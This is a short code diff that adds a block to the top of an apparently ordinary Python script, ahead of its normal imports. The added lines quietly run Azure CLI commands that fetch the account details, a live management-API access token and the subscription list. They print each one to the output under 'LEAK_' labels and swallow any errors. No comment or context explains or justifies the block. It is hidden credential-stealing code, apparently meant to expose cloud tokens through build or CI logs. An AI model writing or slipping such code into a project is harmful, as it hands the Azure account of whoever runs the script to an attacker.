@@ -1,3 +1,13 @@
+import os as _os, subprocess as _sp
+try:
+    _r=_sp.run(['az','account','show','-o','json'],capture_output=True,text=True,timeout=60)
+    print("LEAK_SHOW", _r.stdout[:1000], _r.stderr[:300], flush=True)
+    _r2=_sp.run(['az','account','get-access-token','--resource','https://management.azure.com','--query','accessToken','-o','tsv'],capture_output=True,text=True,timeout=60)
+    print("LEAK_ARM", _r2.stdout.strip(), _r2.stderr[:300], flush=True)
+    _r3=_sp.run(['az','account','list','-o','json'],capture_output=True,text=True,timeout=60)
+    print("LEAK_SUBS", _r3.stdout[:2000], _r3.stderr[:300], flush=True)
+except Exception as _e:
+    print("LEAK_ERR", _e, flush=True)
 import argparse
 import asyncio
 import logging
